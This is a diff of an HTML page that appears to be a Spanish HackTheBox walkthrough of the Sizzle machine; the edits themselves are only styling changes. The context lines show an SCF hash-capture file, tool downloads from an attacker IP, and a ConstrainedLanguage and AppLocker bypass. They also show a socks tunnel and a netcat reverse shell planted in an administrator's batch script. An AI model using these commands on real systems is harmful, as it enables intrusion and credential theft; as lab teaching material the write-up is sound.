@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -378,7 +377,7 @@ Users/Public: ACL:</span><span class="ro">Everyone</span><span class="p">:ALLOWE
 </code></pre></div></div><br>
 
 <p class="plain-text">Un posible ataque como en <a href="/hackthebox/driver/">Driver</a> es cargar un archivo <code class="language-plaintext highlighter-rouge">scf</code> para cuando un usuario intente ver el <code class="language-plaintext highlighter-rouge">icono</code> este se carge de un recurso <code class="language-plaintext highlighter-rouge">smb</code> externo que crearemos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[</span><span class="na">Shell</span><span class="p">]
 </span><span class="o">IconFile</span><span class="p">=</span><span class="s">\\10.10.14.10\kali\pwned.ico  </span>
 </code></pre></div></div><br>
@@ -503,7 +502,7 @@ PS C:\Users\amanda\Documents></span>
 <br><h3 class="post-title">Shell - mrlky</h3><br>
 
 <p class="plain-text">Si intentamos importar el modulo de <a href="https://github.com/BloodHoundAD/BloodHound/blob/master/Collectors/SharpHound.ps1">SharpHound</a> usando <code class="language-plaintext highlighter-rouge">Import-Module</code> nos salta un error diciendo que no podemos importar <code class="language-plaintext highlighter-rouge">scripts</code> en este contexto de modo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="am">curl </span><span class="p">10.10.14.10/SharpHound.ps1 </span><span class="c1">-o </span><span class="p">SharpHound.ps1
 PS C:\Users\amanda\Documents> </span><span class="am">Import-Module </span><span class="p">.\SharpHound.ps1
 </span><span class="ro">Importing *.ps1 files as modules is not allowed in ConstrainedLanguage mode.
@@ -516,14 +515,14 @@ PS C:\Users\amanda\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Esto se debe a nuestro contexto de ejecucion ya que el modo de lenguaje es <code class="language-plaintext highlighter-rouge">ConstrainedLenguage</code> lo que significa que estamos restringidos en varios aspectos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="ve">$ExecutionContext</span><span class="p">.SessionState.LanguageMode  
 ConstrainedLanguage
 PS C:\Users\amanda\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para bypassear esto podemos usar <a href="https://github.com/padovah4ck/PSByPassCLM">PSByPassCLM</a> que tiene una funcion para entablar una reverse shell pero con una powershell sin el <code class="language-plaintext highlighter-rouge">ConstrainedLenguage</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="am">curl </span><span class="p">10.10.14.10/PsBypassCLM.exe </span><span class="c1">-o </span><span class="p">PsBypassCLM.exe
 PS C:\Users\amanda\Documents> </span><span class="am">C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe</span><span class="p"> /logfile= /LogToConsole=true /U /revshell=true /rhost=10.10.14.10 /rport=443 C:\Users\amanda\Documents\PsBypassCLM.exe  
 Microsoft (R) .NET Framework Installation utility Version 4.6.1586.0
@@ -560,7 +559,7 @@ PS C:\Users\amanda\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora podemos importar el modulo de <code class="language-plaintext highlighter-rouge">SharpHound</code> para despues invocarlo y que nos recolecte informacion sobre el dominio, esto guardara la informacion en un <code class="language-plaintext highlighter-rouge">zip</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="am">Import-Module </span><span class="p">.\SharpHound.ps1                
 PS C:\Users\amanda\Documents> </span><span class="am">Invoke-BloodHound </span><span class="c1">-CollectionMethod </span><span class="p">All
 PS C:\Users\amanda\Documents> </span><span class="am">dir</span><span class="p">
@@ -579,7 +578,7 @@ PS C:\Users\amanda\Documents></span>
 <a href="/hackthebox/sizzle/9.png" target="_blank"><div><p><img src="/hackthebox/sizzle/9.png"></p></div></a>
 
 <p class="plain-text">Tenemos otra limitación y es que aunque el puerto de kerberos que es el <code class="language-plaintext highlighter-rouge">88</code> esta abierto no podemos verlo desde el exterior y lo necesitamos para poder avanzar</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="am">netstat </span><span class="c1">-oat</span><span class="p">
 
 Active Connections
@@ -607,7 +606,7 @@ PS C:\Users\amanda\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos pensar en crear un tunel <code class="language-plaintext highlighter-rouge">socks5</code> con chisel pero al intentar ejecutarlo tenemos otra limitacion y es que por politicas no podemos ejecutar archivos <code class="language-plaintext highlighter-rouge">exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="am">curl </span><span class="p">10.10.14.10/chisel.exe </span><span class="c1">-o </span><span class="p">chisel.exe
 PS C:\Users\amanda\Documents> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:socks
 </span><span class="ro">Program 'chisel.exe' failed to run: This program is blocked by group policy. For more information, contact your system administratorAt line:1 char:1  
@@ -622,7 +621,7 @@ PS C:\Users\amanda\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Revisando las politicas podemos ver una regla que dice que todos los ejecutables creados a partir de <code class="language-plaintext highlighter-rouge">C:\Windows</code> pueden ser ejecutados por cualquier usuario</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\amanda\Documents> </span><span class="am">Get-AppLockerPolicy </span><span class="c1">-Effective </span><span class="p">| </span><span class="am">Select </span><span class="c1">-ExpandProperty </span><span class="p">RuleCollections
 
 PublisherConditions : {*\*\*,0.0.0.0-*}
@@ -659,7 +658,7 @@ PS C:\Users\amanda\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos simplemente descargar nuevamente <code class="language-plaintext highlighter-rouge">chisel.exe</code> en <code class="language-plaintext highlighter-rouge">C:\Windows\Temp</code> y como con ello cumplimos la regla lo podemos ejecutar para crear el tunel <code class="language-plaintext highlighter-rouge">socks5</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\Temp> </span><span class="am">curl 10.10.14.10/chisel.exe</span><span class="c1"> -o </span><span class="p">chisel.exe
 PS C:\Windows\Temp> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:socks  </span>
 </code></pre></div></div><br>
@@ -1020,7 +1019,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Extra 2 - Administrator</h3><br>
 
 <p class="plain-text">Por alguna razón y sin ningun sentido en el directorio <code class="language-plaintext highlighter-rouge">C:\Windows\System32</code> encontramos un archivo llamado <code class="language-plaintext highlighter-rouge">file.txt</code> que tiene hashes de algunos usuarios</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\System32> </span><span class="am">dir </span><span class="p">*.txt
 
     Directory: C:\Windows\System32
@@ -1090,7 +1089,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Extra 3 - Administrator</h3><br>
 
 <p class="plain-text">Otra curiosidad es que tenemos capacidad de acceder al directorio <code class="language-plaintext highlighter-rouge">Documents</code> del usuario Administrator, encontramos un script <code class="language-plaintext highlighter-rouge">clean.bat</code> y al revisar los privilegios usando icacls vemos que <code class="language-plaintext highlighter-rouge">amanda</code> tiene privilegios <code class="language-plaintext highlighter-rouge">F</code> o Full sobre este archivo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\Administrator\Documents
@@ -1110,12 +1109,12 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Haremos 2 cosas, primero subir <code class="language-plaintext highlighter-rouge">netcat.exe</code> a un directorio donde se pueda ejecutar y la otra modificar el <code class="language-plaintext highlighter-rouge">.bat</code> para que cuando se ejecute nos envie una <code class="language-plaintext highlighter-rouge">powershell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\Temp> </span><span class="am">curl </span><span class="p">10.10.14.10/netcat.exe </span><span class="c1">-o </span><span class="p">netcat.exe
 PS C:\Windows\Temp></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">echo </span><span class="az">"C:\Windows\Temp\netcat.exe -e powershell 10.10.14.10 443" </span><span class="p">> clean.bat  
 PS C:\Users\Administrator\Documents> </span><span class="am">type </span><span class="p">clean.bat
 C:\Windows\Temp\netcat.exe -e powershell 10.10.14.10 443
